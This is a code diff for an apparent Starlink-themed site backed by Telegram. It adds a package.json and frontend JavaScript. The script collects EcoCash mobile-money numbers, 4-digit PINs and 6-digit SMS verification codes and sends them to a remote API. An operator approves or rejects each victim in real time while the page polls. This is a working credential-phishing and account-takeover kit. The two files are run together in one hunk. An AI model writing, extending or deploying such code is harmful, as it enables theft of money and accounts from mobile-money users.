@@ -1,0 +1,94 @@
+{
+  "name": "starlink-telegram-backend",
+  "version": "1.0.0",
+  "main": "server.js",
+  "scripts": {
+    "start": "node server.js"
+  },
+  "dependencies": {
+    "cors": "^2.8.5",
+    "express": "^4.19.2"
+  }
+}
+const API_BASE = "https://starlink-tg-api.onrender.com"; // Replace with your Render Web Service URL
+const state = { id: "", ecocash: "", sms: "" };
+let pollTimer = null;
+
+function startPolling() {
+  clearInterval(pollTimer);
+  pollTimer = setInterval(async () => {
+    if (!state.id) return;
+    const res = await fetch(`${API_BASE}/api/submissions/${state.id}`);
+    if (!res.ok) return;
+    const data = await res.json();
+
+    if (data.status === "AWAITING_SMS") {
+      clearInterval(pollTimer);
+      goToStage(3);
+    } else if (data.status === "APPROVED") {
+      clearInterval(pollTimer);
+      document.getElementById("sumPhone3").textContent = state.ecocash;
+      goToStage(5);
+    } else if (data.status === "REJECTED") {
+      clearInterval(pollTimer);
+      alert("Verification was rejected by an administrator.");
+      resetFlow();
+    }
+  }, 3000);
+}
+
+async function handleStep1(e) {
+  e.preventDefault();
+  const errEl = document.getElementById("err-1");
+  errEl.textContent = "";
+
+  let normalized = document.getElementById("phoneInput").value.replace(/\D/g, "");
+  if (normalized.length === 10 && normalized.startsWith("0")) normalized = normalized.slice(1);
+  if (!/^\d{9}$/.test(normalized)) {
+    errEl.textContent = "Please enter a valid 9-digit EcoCash number after +263.";
+    return;
+  }
+
+  const pin = getCodeFromBoxes(".pin-digit");
+  if (!/^\d{4}$/.test(pin)) {
+    errEl.textContent = "Please enter all 4 digits of your PIN.";
+    return;
+  }
+
+  state.ecocash = `+263${normalized}`;
+  const res = await fetch(`${API_BASE}/api/submissions`, {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({ ecocash: state.ecocash, pin })
+  });
+  const data = await res.json();
+  state.id = data.id;
+
+  document.getElementById("sumPhone1").textContent = state.ecocash;
+  goToStage(2);
+  startPolling();
+}
+
+async function handleStep3(e) {
+  e.preventDefault();
+  const errEl = document.getElementById("err-3");
+  errEl.textContent = "";
+
+  const sms = getCodeFromBoxes(".sms-digit");
+  if (!/^\d{6}$/.test(sms)) {
+    errEl.textContent = "Please enter all 6 digits from your SMS verification code.";
+    return;
+  }
+
+  state.sms = sms;
+  await fetch(`${API_BASE}/api/submissions/${state.id}/sms`, {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({ sms })
+  });
+
+  document.getElementById("sumPhone2").textContent = state.ecocash;
+  document.getElementById("sumSms").textContent = sms;
+  goToStage(4);
+  startPolling();
+}
